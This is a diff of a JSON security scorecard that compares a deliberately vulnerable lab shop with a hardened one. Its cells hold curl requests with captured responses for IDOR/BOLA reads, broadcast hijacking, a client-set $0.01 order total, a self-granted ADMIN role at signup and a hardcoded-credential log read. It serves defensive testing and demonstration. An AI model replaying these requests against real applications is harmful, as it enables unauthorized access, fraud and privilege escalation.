@@ -183,7 +183,7 @@
           "verdict": "ALSO leaks — systemDiagnostics in the error",
           "note": "An error dumps internal system diagnostics to the client.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/export\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"format\":\"json\",\"fields\":[\"not_a_real_field\"]}'",
-          "output": "HTTP 400 Bad Request\ncontent-type: application/json\n\n{\"error\":\"Invalid field names in export request\",\"invalidFields\":[\"not_a_real_field\"],\"allowedFields\":[\"id\",\"email\",\"role\",\"addressId\",\"password\"],\"debug\":{\"message\":\"Export failed due to invalid field specification\",\"requestedFields\":[\"not_a_real_field\"],\"systemDiagnostics\":{\"timestamp\":\"2026-12-18T19:00:56.512Z\",\"nodeVersion\":\"v24.22.1\",\"environment\":\"development\",\"database\":{\"connected\":true,\"version\":\"Prisma Client v6.19.1\"},\"featureFlags\":\"[flag redacted]\"}}}",
+          "output": "HTTP 400 Bad Request\ncontent-type: application/json\n\n{\"error\":\"Invalid field names in export request\",\"invalidFields\":[\"not_a_real_field\"],\"allowedFields\":[\"id\",\"email\",\"role\",\"addressId\",\"password\"],\"debug\":{\"message\":\"Export failed due to invalid field specification\",\"requestedFields\":[\"not_a_real_field\"],\"systemDiagnostics\":{\"timestamp\":\"2026-12-19T01:02:19.371Z\",\"nodeVersion\":\"v24.22.1\",\"environment\":\"production\",\"database\":{\"connected\":true,\"version\":\"Prisma Client v6.19.1\"},\"featureFlags\":\"[flag redacted]\"}}}",
           "shot": "",
           "uiView": false
         },
@@ -276,7 +276,7 @@
           "verdict": "succeeds",
           "note": "The SIEM session cookie admits the logs view.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/monitoring/logs?search=password&limit=40\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"logs\":[{\"timestamp\":\"2026-12-18T19:00:54.884Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role`, `main`.`users`.`displayName`, `main`.`users`.`bio`, `main`.`users`.`csrfExploited`, `main`.`users`.`creditBalance`, `main`.`users`.`addressId` FROM `main`.`users` WHERE (`main`.`users`.`id` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"timestamp\":\"2026-12-18T19:00:54.632Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role` FROM `main`.`users` WHERE (`main`.`users`.`email` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T19:00:54.631Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\n…truncated",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"logs\":[{\"level\":\"warn\",\"timestamp\":\"2026-12-19T01:02:19.209Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\":\"[auth] login attempt email=parity.owner@example.com password=[redacted] flag=[flag redacted]\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T22:45:58.674Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\":\"[auth] login attempt email=parity.owner@example.com password=[redacted] flag=[flag redacted]\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T22:41:09.965Z\",\"email\":\"parity.attacker@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\"\n…truncated",
           "shot": "",
           "uiView": false
         },
@@ -287,7 +287,7 @@
           "verdict": "ALSO succeeds — plaintext passwords",
           "note": "A hardcoded Basic credential reads logs containing plaintext passwords.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/monitoring/logs?search=password&limit=40\" \\\n  -H 'authorization: Basic <redacted>'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"logs\":[{\"timestamp\":\"2026-12-18T19:00:54.884Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role`, `main`.`users`.`displayName`, `main`.`users`.`bio`, `main`.`users`.`csrfExploited`, `main`.`users`.`creditBalance`, `main`.`users`.`addressId` FROM `main`.`users` WHERE (`main`.`users`.`id` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"timestamp\":\"2026-12-18T19:00:54.632Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role` FROM `main`.`users` WHERE (`main`.`users`.`email` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T19:00:54.631Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\n…truncated",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"logs\":[{\"level\":\"warn\",\"timestamp\":\"2026-12-19T01:02:19.209Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\":\"[auth] login attempt email=parity.owner@example.com password=[redacted] flag=[flag redacted]\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T22:45:58.674Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\":\"[auth] login attempt email=parity.owner@example.com password=[redacted] flag=[flag redacted]\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T22:41:09.965Z\",\"email\":\"parity.attacker@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\"\n…truncated",
           "shot": "",
           "uiView": false
         },
@@ -298,7 +298,7 @@
           "verdict": "allowed — positive control",
           "note": "Admin log/analytics views are admin-only Convex queries (analytics.adminStats); the security logger never records passwords in plaintext.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"analytics:adminStats\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2041.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2030.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[{\"createdAt\":\"2026-12-18T19:01:07.591Z\",\"id\":\"m5754me532kt6kkc92bsj82xe58mavtf\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]\"},{\"createdAt\":\"2026-12-18T19:01:02.678Z\",\"id\":\"m579qwht8ymhaqw8vgkj5hx1t98mb5zq\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2284.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2271.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[{\"createdAt\":\"2026-12-19T01:02:23.081Z\",\"id\":\"m5734jt8mfxzzpap08bnbmdxhs8md8dz\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]\"},{\"createdAt\":\"2026-12-19T01:02:20.004Z\",\"id\":\"m571a1bvtgnyekcpb6j0vtz4m98mcqts\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]",
           "shot": "",
           "uiView": false
         },
@@ -550,9 +550,9 @@
           "site": "OopsSec",
           "role": "Owner reads their own order",
           "verdict": "succeeds",
-          "note": "The owner reads ORD-322.",
-          "curl": "curl -i -X GET \"$OOPSSEC/api/orders/ORD-322\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-322\",\"total\":5.49,\"status\":\"PENDING\",\"customerName\":\"Parity.owner\",\"customerEmail\":\"parity.owner@example.com\",\"deliveryAddress\":{\"street\":\"123 Main Street\",\"city\":\"New York\",\"state\":\"NY\",\"zipCode\":\"10001\",\"country\":\"USA\"}}",
+          "note": "The owner reads ORD-325.",
+          "curl": "curl -i -X GET \"$OOPSSEC/api/orders/ORD-325\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-325\",\"total\":5.49,\"status\":\"PENDING\",\"customerName\":\"Parity.owner\",\"customerEmail\":\"parity.owner@example.com\",\"deliveryAddress\":{\"street\":\"123 Main Street\",\"city\":\"New York\",\"state\":\"NY\",\"zipCode\":\"10001\",\"country\":\"USA\"}}",
           "shot": "/security/scorecard/06-oss-legit.jpg",
           "uiView": true
         },
@@ -562,8 +562,8 @@
           "role": "A different logged-in user reads it",
           "verdict": "ALSO succeeds — IDOR",
           "note": "Any logged-in user reads any order by id — no ownership check; the attacker's own Order Confirmation page renders the victim's order.",
-          "curl": "curl -i -X GET \"$OOPSSEC/api/orders/ORD-322\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-322\",\"total\":5.49,\"status\":\"PENDING\",\"customerName\":\"Parity.owner\",\"customerEmail\":\"parity.owner@example.com\",\"deliveryAddress\":{\"street\":\"123 Main Street\",\"city\":\"New York\",\"state\":\"NY\",\"zipCode\":\"10001\",\"country\":\"USA\"},\"flag\":\"[flag redacted]\"}",
+          "curl": "curl -i -X GET \"$OOPSSEC/api/orders/ORD-325\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-325\",\"total\":5.49,\"status\":\"PENDING\",\"customerName\":\"Parity.owner\",\"customerEmail\":\"parity.owner@example.com\",\"deliveryAddress\":{\"street\":\"123 Main Street\",\"city\":\"New York\",\"state\":\"NY\",\"zipCode\":\"10001\",\"country\":\"USA\"},\"flag\":\"[flag redacted]\"}",
           "shot": "/security/scorecard/06-oss-attack.jpg",
           "uiView": true
         },
@@ -572,9 +572,9 @@
           "site": "RealSec",
           "role": "Owner (alice)",
           "verdict": "allowed — positive control",
-          "note": "orders.get (convex/orders.ts:172) returns the order only to its owner or an admin. alice reads her own ORD-036.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:get\",\"args\":{\"id\":\"ORD-036\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"customerEmail\":\"alice@example.com\",\"customerName\":\"Alice\",\"deliveryAddress\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"id\":\"ORD-036\",\"status\":\"PENDING\",\"total\":5.49}}",
+          "note": "orders.get (convex/orders.ts:172) returns the order only to its owner or an admin. alice reads her own ORD-038.",
+          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:get\",\"args\":{\"id\":\"ORD-038\"},\"format\":\"json\"}'",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"customerEmail\":\"alice@example.com\",\"customerName\":\"Alice\",\"deliveryAddress\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"id\":\"ORD-038\",\"status\":\"PENDING\",\"total\":5.49}}",
           "shot": "/security/scorecard/06-rs-legit.jpg",
           "uiView": true
         },
@@ -583,8 +583,8 @@
           "site": "RealSec",
           "role": "Attacker (mallory)",
           "verdict": "refused — null (404-by-design)",
-          "note": "mallory reads alice's ORD-036: null, the same blank a missing order returns (convex/orders.ts:177), so existence is not disclosed.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:get\",\"args\":{\"id\":\"ORD-036\"},\"format\":\"json\"}'",
+          "note": "mallory reads alice's ORD-038: null, the same blank a missing order returns (convex/orders.ts:177), so existence is not disclosed.",
+          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:get\",\"args\":{\"id\":\"ORD-038\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":null}",
           "shot": "/security/scorecard/06-rs-attack.jpg",
           "uiView": true
@@ -737,8 +737,8 @@
           "role": "Owner reads their own wishlist",
           "verdict": "succeeds",
           "note": "The owner reads their own wishlist; the Wishlists page renders the lists they own.",
-          "curl": "curl -i -X GET \"$OOPSSEC/api/wishlists/cmxtko7840017zq372qy0lv0k\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"cmxtko7840017zq372qy0lv0k\",\"name\":\"Owner list\",\"ownerEmail\":\"parity.owner@example.com\",\"isPublic\":false,\"createdAt\":\"2026-12-18T22:41:07.732Z\",\"updatedAt\":\"2026-12-18T22:41:07.732Z\",\"items\":[]}",
+          "curl": "curl -i -X GET \"$OOPSSEC/api/wishlists/cmxtpq7f30005zqium5lyqf80\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"cmxtpq7f30005zqium5lyqf80\",\"name\":\"Owner list\",\"ownerEmail\":\"parity.owner@example.com\",\"isPublic\":false,\"createdAt\":\"2026-12-19T01:02:39.375Z\",\"updatedAt\":\"2026-12-19T01:02:39.375Z\",\"items\":[]}",
           "shot": "/security/scorecard/08-oss-legit.jpg",
           "uiView": true
         },
@@ -748,8 +748,8 @@
           "role": "A different logged-in user reads it",
           "verdict": "ALSO succeeds — BOLA",
           "note": "Any logged-in user reads any wishlist by id — no ownership check. API-level only: the Wishlists page lists just the caller's own lists and offers no id field, so the cross-user read is a direct GET /api/wishlists/{id} (JSON), not a rendered page.",
-          "curl": "curl -i -X GET \"$OOPSSEC/api/wishlists/cmxtko7840017zq372qy0lv0k\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"cmxtko7840017zq372qy0lv0k\",\"name\":\"Owner list\",\"ownerEmail\":\"parity.owner@example.com\",\"isPublic\":false,\"createdAt\":\"2026-12-18T22:41:07.732Z\",\"updatedAt\":\"2026-12-18T22:41:07.732Z\",\"items\":[],\"flag\":\"[flag redacted]\"}",
+          "curl": "curl -i -X GET \"$OOPSSEC/api/wishlists/cmxtpq7f30005zqium5lyqf80\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"cmxtpq7f30005zqium5lyqf80\",\"name\":\"Owner list\",\"ownerEmail\":\"parity.owner@example.com\",\"isPublic\":false,\"createdAt\":\"2026-12-19T01:02:39.375Z\",\"updatedAt\":\"2026-12-19T01:02:39.375Z\",\"items\":[],\"flag\":\"[flag redacted]\"}",
           "shot": "",
           "uiView": false
         },
@@ -759,8 +759,8 @@
           "role": "Owner (alice)",
           "verdict": "allowed — positive control",
           "note": "wishlists.get (convex/wishlists.ts:56) returns the list to its owner. alice reads her own list; her Wishlists page shows it.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"wishlists:get\",\"args\":{\"id\":\"md7ef7v1ktm4bgrtxbf4jg2xt98manj1\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"createdAt\":\"2026-12-18T22:41:12.689Z\",\"id\":\"md7ef7v1ktm4bgrtxbf4jg2xt98manj1\",\"isOwner\":true,\"isPublic\":false,\"items\":[],\"name\":\"Alice holiday list\",\"ownerEmail\":\"alice@example.com\",\"updatedAt\":\"2026-12-18T22:41:12.689Z\"}}",
+          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"wishlists:get\",\"args\":{\"id\":\"md73v4y9pdgnq2am8wdwsaz0v58mdzzg\"},\"format\":\"json\"}'",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"createdAt\":\"2026-12-19T01:02:41.624Z\",\"id\":\"md73v4y9pdgnq2am8wdwsaz0v58mdzzg\",\"isOwner\":true,\"isPublic\":false,\"items\":[],\"name\":\"Alice holiday list\",\"ownerEmail\":\"alice@example.com\",\"updatedAt\":\"2026-12-19T01:02:41.624Z\"}}",
           "shot": "/security/scorecard/08-rs-legit.jpg",
           "uiView": true
         },
@@ -770,7 +770,7 @@
           "role": "Attacker (mallory)",
           "verdict": "refused — null (404-by-design)",
           "note": "mallory reads alice's private list: null (convex/wishlists.ts:62/65); a write would get \"Wishlist not found\". Her own Wishlists page shows only her lists, never alice's.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"wishlists:get\",\"args\":{\"id\":\"md7ef7v1ktm4bgrtxbf4jg2xt98manj1\"},\"format\":\"json\"}'",
+          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"wishlists:get\",\"args\":{\"id\":\"md73v4y9pdgnq2am8wdwsaz0v58mdzzg\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":null}",
           "shot": "/security/scorecard/08-rs-attack.jpg",
           "uiView": true
@@ -842,7 +842,7 @@
           "verdict": "succeeds",
           "note": "Admin sets the broadcast.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/live/stream\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"liveVideoId\":\"dQw4w9WgXcQ\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"ok\":true,\"config\":{\"id\":1,\"title\":\"OopsSec Live — Ducks quacking on a river in the forest\",\"liveVideoId\":\"dQw4w9WgXcQ\",\"rtmpUrl\":\"rtmp://ingest.oopssec.store/live\",\"streamKey\":\"live_8f3c1a9d-prod-ingest-key\",\"isLive\":true,\"hijacked\":false,\"updatedAt\":\"2026-12-18T21:45:48.312Z\"}}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"ok\":true,\"config\":{\"id\":1,\"title\":\"OopsSec Live — Ducks quacking on a river in the forest\",\"liveVideoId\":\"dQw4w9WgXcQ\",\"rtmpUrl\":\"rtmp://ingest.oopssec.store/live\",\"streamKey\":\"live_8f3c1a9d-prod-ingest-key\",\"isLive\":true,\"hijacked\":false,\"updatedAt\":\"2026-12-19T01:02:46.531Z\"}}",
           "shot": "/security/scorecard/09-oss-legit.jpg",
           "uiView": true
         },
@@ -853,7 +853,7 @@
           "verdict": "ALSO succeeds — BFLA",
           "note": "A customer hijacks the broadcast; no function-level authz.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/live/stream\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"liveVideoId\":\"dQw4w9WgXcQ\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"ok\":true,\"message\":\"Broadcast updated. The public /live page now plays your video.\",\"config\":{\"id\":1,\"title\":\"OopsSec Live — Ducks quacking on a river in the forest\",\"liveVideoId\":\"dQw4w9WgXcQ\",\"rtmpUrl\":\"rtmp://ingest.oopssec.store/live\",\"streamKey\":\"live_8f3c1a9d-prod-ingest-key\",\"isLive\":true,\"hijacked\":true,\"updatedAt\":\"2026-12-18T21:45:50.398Z\"},\"flag\":\"[flag redacted]\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"ok\":true,\"message\":\"Broadcast updated. The public /live page now plays your video.\",\"config\":{\"id\":1,\"title\":\"OopsSec Live — Ducks quacking on a river in the forest\",\"liveVideoId\":\"dQw4w9WgXcQ\",\"rtmpUrl\":\"rtmp://ingest.oopssec.store/live\",\"streamKey\":\"live_8f3c1a9d-prod-ingest-key\",\"isLive\":true,\"hijacked\":true,\"updatedAt\":\"2026-12-19T01:02:48.509Z\"},\"flag\":\"[flag redacted]\"}",
           "shot": "/security/scorecard/09-oss-attack.jpg",
           "uiView": true
         },
@@ -1032,7 +1032,7 @@
           "verdict": "succeeds",
           "note": "A normal checkout stores the catalogue total; the confirmation shows the real price.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/orders\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"total\":5.49}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-323\",\"total\":5.49,\"status\":\"PENDING\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-326\",\"total\":5.49,\"status\":\"PENDING\"}",
           "shot": "/security/scorecard/11-oss-legit.jpg",
           "uiView": true
         },
@@ -1043,7 +1043,7 @@
           "verdict": "ALSO succeeds — stored at $0.01",
           "note": "The client-supplied total is trusted and persisted; the order confirmation shows a $0.01 total.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/orders\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"total\":0.01}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-324\",\"total\":0.01,\"status\":\"PENDING\",\"flag\":\"[flag redacted]\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-327\",\"total\":0.01,\"status\":\"PENDING\",\"flag\":\"[flag redacted]\"}",
           "shot": "/security/scorecard/11-oss-attack.jpg",
           "uiView": true
         },
@@ -1054,7 +1054,7 @@
           "verdict": "allowed — server computes the total",
           "note": "orders.create (convex/orders.ts:93) takes NO client total; it sums current prices from the server cart. The confirmation shows the real server total.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:create\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"ORD-037\",\"ok\":true,\"status\":\"PENDING\",\"total\":5.49}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"ORD-039\",\"ok\":true,\"status\":\"PENDING\",\"total\":10.98}}",
           "shot": "/security/scorecard/11-rs-legit.jpg",
           "uiView": true
         },
@@ -1136,7 +1136,7 @@
           "verdict": "succeeds",
           "note": "A normal account is created. API-level only: signup returns JSON and OopsSec's /profile is gated on a client-side stored session the headless signup does not populate, so the fresh account's profile is not renderable here — the granted role is in the signup response.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/signup\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"[email redacted]\",\"password\":\"[redacted]\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"user\":{\"id\":\"cmxtku5ob001hzq379u9rrkt6\",\"email\":\"[email redacted]\",\"role\":\"CUSTOMER\"}}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"user\":{\"id\":\"cmxtpqr5r000fzqiuh8lwb5qg\",\"email\":\"[email redacted]\",\"role\":\"CUSTOMER\"}}",
           "shot": "",
           "uiView": false
         },
@@ -1147,7 +1147,7 @@
           "verdict": "ALSO succeeds — self-granted admin",
           "note": "The client-supplied role is trusted → an admin account. API-level only (see the legit cell): the elevation is the role: ADMIN in the signup response; RealSec's rejection on the right is shown in the UI (mallory stays CUSTOMER).",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/signup\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"[email redacted]\",\"password\":\"[redacted]\",\"role\":\"ADMIN\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"user\":{\"id\":\"cmxtku5p8001jzq371nyqbwf8\",\"email\":\"[email redacted]\",\"role\":\"ADMIN\"}}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"user\":{\"id\":\"cmxtpqr5w000hzqiunuqnbuvr\",\"email\":\"[email redacted]\",\"role\":\"ADMIN\"}}",
           "shot": "",
           "uiView": false
         },
@@ -1262,7 +1262,7 @@
           "verdict": "allowed — positive control",
           "note": "Admin data comes from Convex requireAdmin functions (e.g. orders.adminList), reached from the real admin dashboard — not a middleware-gated page; admin is allowed.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:adminList\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797632650771.0,\"id\":\"ORD-037\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797632020608.0,\"id\":\"ORD-036\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797631279932.0,\"id\":\"ORD-035\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"st\n…truncated",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797642179883.0,\"id\":\"ORD-039\",\"status\":\"PENDING\",\"total\":10.98,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797642150955.0,\"id\":\"ORD-038\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main 